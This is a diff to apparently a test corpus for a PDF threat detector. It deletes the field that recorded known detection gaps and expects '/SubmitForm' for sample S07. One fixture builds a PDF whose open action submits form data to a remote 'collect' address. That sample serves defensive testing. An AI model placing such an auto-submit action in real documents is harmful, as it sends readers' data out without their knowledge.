@@ -17,7 +17,6 @@ class Document:
     expected_indicators: frozenset
     expected_severity: str
     data: bytes
-    gap: str = ""  # why the detector is known to miss part of the ground truth
 
 
 def raw_pdf(catalog: bytes = b"", page: bytes = b"", objects: tuple = ()) -> bytes:
@@ -74,8 +73,8 @@ def encrypted_pdf() -> bytes:
     return _written(writer)
 
 
-def _document(identifier, label, title, indicators, severity, data, gap=""):
-    return Document(identifier, label, title, frozenset(indicators), severity, data, gap)
+def _document(identifier, label, title, indicators, severity, data):
+    return Document(identifier, label, title, frozenset(indicators), severity, data)
 
 
 def build_corpus() -> list[Document]:
@@ -119,7 +118,6 @@ def build_corpus() -> list[Document]:
             ["/RichMedia"],
             "low",
             raw_pdf(page=rich),
-            gap="The detector matches a /RichMedia dictionary key; this annotation names it as a /Subtype value.",
         ),
         _document(
             "S01",
@@ -173,9 +171,8 @@ def build_corpus() -> list[Document]:
             "S07",
             "suspicious",
             "Form data sent to a remote address on open",
-            ["/OpenAction"],
+            ["/OpenAction", "/SubmitForm"],
             "medium",
             raw_pdf(catalog=b"/OpenAction << /S /SubmitForm /F (https://example.org/collect) >>"),
-            gap="No rule covers form submission; only the open trigger is scored, which stays below the threshold.",
         ),
     ]
